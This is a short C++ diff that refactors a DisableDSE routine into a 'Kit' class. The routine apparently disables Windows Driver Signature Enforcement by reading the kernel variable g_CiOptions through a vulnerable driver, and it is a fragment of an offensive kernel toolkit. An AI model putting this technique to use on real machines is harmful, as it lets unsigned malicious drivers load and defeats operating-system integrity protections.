@@ -1,7 +1,7 @@
-#include "dsedisable.h"
+#include "kit.h"
 using namespace std;
 
-void DisableDSE(VulnerableDriver& driver, const kerneloffsets& offsets){
+void Kit::DisableDSE(){
 	UINT64 block;
 	driver.Read(&block, offsets.g_CiOptions, 0x8);
 	UINT32 options = (UINT32)(block & 0xFFFFFFFF); //swap to real size
